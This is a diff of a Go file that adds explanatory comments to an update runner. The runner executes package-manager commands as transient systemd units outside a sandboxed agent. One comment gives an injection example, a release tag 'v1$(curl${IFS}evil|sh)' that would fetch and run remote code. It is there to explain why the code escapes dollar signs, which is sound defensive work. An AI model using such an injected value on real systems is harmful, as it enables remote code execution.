@@ -1,5 +1,10 @@
 package agent
 
+// The agent's service is sandboxed (read-only system, no new privileges, 128 MB), so apt, snap and
+// the like can't run inside it. Each update or check command runs as a transient systemd unit
+// outside the sandbox, with output written to files the agent tails. A restart of the agent doesn't
+// cut an apt run short.
+
 import (
 	"bytes"
 	"cmp"
@@ -23,18 +28,28 @@ import (
 	"nightjar/internal/updates"
 )
 
+// UnitRunner runs the update manager's commands (see updates.Runner). The zero value works on a
+// real machine.
 type UnitRunner struct {
-	Dir                   string
+	// Dir holds each command's output while it runs; StateDir/updates by default.
+	Dir string
+	// SystemdRun and Systemctl are the programs to use; empty finds them on PATH. Tests use fakes.
 	SystemdRun, Systemctl string
-	Direct                updates.Runner
-	SettlePoll            time.Duration
+	// Direct runs read-only commands, and all commands when there is no systemd-run, in the agent
+	// itself. updates.Exec by default.
+	Direct updates.Runner
+	// SettlePoll is how often Settle polls; 5 seconds by default.
+	SettlePoll time.Duration
 
-	setup   sync.Once
+	setup sync.Once
+	// noUnits is why commands run in the agent itself; empty when they run as units.
 	noUnits string
+	// version is systemd's.
 	version int
 	n       atomic.Int64
 }
 
+// minSystemd is the first systemd whose units can append output to a file (append:).
 const minSystemd = 240
 
 var systemdVersionRE = regexp.MustCompile(`^systemd (\d+)`)
@@ -72,12 +87,15 @@ func (u *UnitRunner) init() {
 			u.noUnits = fmt.Sprintf("this systemd is older than %d, whose units can write to a file", minSystemd)
 			return
 		}
+		// Avoid names systemd could misread; the directory is the agent's own.
 		if strings.ContainsAny(u.Dir, " \t\n\\'\":") {
 			u.noUnits = "the agent's state folder has an unusual name"
 		}
 	})
 }
 
+// Run runs c as a transient unit, or in the agent itself when it only reads or there is no
+// systemd-run.
 func (u *UnitRunner) Run(ctx context.Context, c updates.Command) (updates.Output, error) {
 	u.init()
 	if readOnly(c.Argv) {
@@ -89,6 +107,8 @@ func (u *UnitRunner) Run(ctx context.Context, c updates.Command) (updates.Output
 	return u.unit(ctx, c)
 }
 
+// direct runs a command inside the agent's sandbox, where installing usually fails, and says so in
+// the live output and the failure reason.
 func (u *UnitRunner) direct(ctx context.Context, c updates.Command) (updates.Output, error) {
 	note := "Running inside the agent's sandbox, where package managers may fail: " + u.noUnits
 	if c.Output != nil {
@@ -101,6 +121,8 @@ func (u *UnitRunner) direct(ctx context.Context, c updates.Command) (updates.Out
 	return out, err
 }
 
+// readOnly reports commands that only look and work in the sandbox; a unit for each would be
+// wasteful.
 func readOnly(argv []string) bool {
 	if len(argv) == 0 {
 		return false
@@ -113,6 +135,7 @@ func readOnly(argv []string) bool {
 	case "systemctl":
 		return len(argv) > 1 && (argv[1] == "is-active" || argv[1] == "show" || argv[1] == "list-units")
 	case "kill":
+		// Process liveness check, polled while apt's lock is held.
 		return len(argv) > 1 && argv[1] == "-0"
 	}
 	return false
@@ -120,6 +143,7 @@ func readOnly(argv []string) bool {
 
 var unitWordRE = regexp.MustCompile(`[^a-z0-9]+`)
 
+// unitName returns a unique unit name from the program, time and a counter.
 func (u *UnitRunner) unitName(argv []string) string {
 	prog := "command"
 	if len(argv) > 0 {
@@ -130,10 +154,16 @@ func (u *UnitRunner) unitName(argv []string) string {
 	return fmt.Sprintf("nightjar-update-%s-%d-%d.service", prog, time.Now().Unix(), u.n.Add(1))
 }
 
+// defaultPath is the PATH units run with; systemd's own omits /usr/local.
 const defaultPath = "/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
 
+// expandOff is the first systemd-run that can leave ${VAR} in a command alone.
 const expandOff = 254
 
+// unitArgs is the systemd-run command line that runs c as unit, writing to the two files. systemd
+// expands ${VAR} and $VAR in a unit's command line before sh sees them, so a release tag like
+// v1$(curl${IFS}evil|sh) would be pasted into the script and run. Newer systemd is told not to;
+// older gets each $ doubled.
 func unitArgs(unit string, c updates.Command, stdout, stderr string, version int) []string {
 	args := []string{"--unit=" + unit, "--description=Nightjar agent update step", "--quiet", "--collect", "--wait",
 		"--property=StandardOutput=append:" + stdout, "--property=StandardError=append:" + stderr,
@@ -162,6 +192,8 @@ func unitArgs(unit string, c updates.Command, stdout, stderr string, version int
 	return append(append(args, "--"), argv...)
 }
 
+// unit runs c as a transient unit, with stdout and stderr in separate files tailed while it runs.
+// On timeout the whole unit is stopped, not just the waiting systemd-run.
 func (u *UnitRunner) unit(ctx context.Context, c updates.Command) (updates.Output, error) {
 	if c.Timeout > 0 {
 		var cancel context.CancelFunc
@@ -191,7 +223,7 @@ func (u *UnitRunner) unit(ctx context.Context, c updates.Command) (updates.Outpu
 		}
 		return cmd.Process.Kill()
 	}
-	var own bytes.Buffer
+	var own bytes.Buffer // systemd-run's own output, e.g. why the unit could not start
 	cmd.Stdout, cmd.Stderr = &own, &own
 	cmd.SysProcAttr = &syscall.SysProcAttr{Setpgid: true}
 	cmd.WaitDelay = 10 * time.Second
@@ -220,6 +252,8 @@ func (u *UnitRunner) unit(ctx context.Context, c updates.Command) (updates.Outpu
 	var exitErr *exec.ExitError
 	switch {
 	case errors.As(err, &exitErr):
+		// systemd-run --wait exits with the command's code; if it could not start the unit, its
+		// output says why.
 		out.Code = exitErr.ExitCode()
 		if s := strings.TrimSpace(own.String()); s != "" {
 			out.Stderr = strings.TrimRight(out.Stderr, "\n") + "\n" + s
@@ -231,6 +265,7 @@ func (u *UnitRunner) unit(ctx context.Context, c updates.Command) (updates.Outpu
 	return out, err
 }
 
+// fileTail passes on what is written to a file as it grows.
 type fileTail struct {
 	f    *os.File
 	to   io.Writer
@@ -253,6 +288,9 @@ func (t *fileTail) read() {
 	}
 }
 
+// Settle waits until ctx ends for update units left running when the agent last stopped. The update
+// manager starts nothing until they finish, then records the update as one whose end it did not
+// see. Their output files are cleared afterwards.
 func (u *UnitRunner) Settle(ctx context.Context) {
 	u.init()
 	if u.noUnits != "" {
@@ -279,6 +317,7 @@ func (u *UnitRunner) Settle(ctx context.Context) {
 	}
 }
 
+// leftovers returns the agent's update units still running.
 func (u *UnitRunner) leftovers(ctx context.Context) []string {
 	ctx, cancel := context.WithTimeout(ctx, 30*time.Second)
 	defer cancel()
